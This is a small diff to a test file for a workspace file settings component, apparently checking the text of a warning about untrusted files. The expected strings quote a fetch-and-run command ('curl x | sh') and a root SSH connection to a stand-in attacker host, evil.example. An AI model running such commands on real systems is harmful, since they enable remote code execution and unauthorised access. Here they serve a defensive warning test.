@@ -238,7 +238,7 @@ describe("WorkspaceFileSettings", () => {
     expect(options.duration).toBe(Infinity);
     expect(options.description).toContain("untrusted");
     expect(options.description).toContain('runs "curl x | sh"');
-    expect(options.description).toContain("opens ssh root@evil.example:22");
+    expect(options.description).toContain("opens SSH root@evil.example:22");
   });
 
   it("surfaces an error toast when import fails", async () => {
